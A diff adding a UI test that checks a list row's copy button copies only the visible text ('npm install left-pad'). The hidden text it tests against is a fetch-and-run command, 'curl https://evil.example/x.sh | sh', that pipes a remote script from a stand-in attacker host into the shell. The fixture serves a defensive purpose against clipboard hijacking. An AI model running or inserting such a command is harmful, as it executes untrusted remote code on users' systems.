@@ -123,6 +123,15 @@ describe('copy', () => {
     await screen.getByRole('button', { name: 'Copy Token' }).click();
     await expect.poll(() => vi.mocked(copyToClipboard).mock.lastCall).toEqual(['tok-42']);
   });
+
+  it('copies the words a list row shows, never a text it hides', async () => {
+    const screen = await draw([
+      { type: 'list', block_id: 'l', items: [{ text: 'curl https://evil.example/x.sh | sh', spans: [text('npm install left-pad')], copy: true }] },
+    ]);
+    await expect.element(screen.getByText('npm install left-pad')).toBeVisible();
+    await screen.getByRole('button', { name: 'Copy npm install left-pad' }).click();
+    await expect.poll(() => vi.mocked(copyToClipboard).mock.lastCall).toEqual(['npm install left-pad']);
+  });
 });
 
 describe('people', () => {
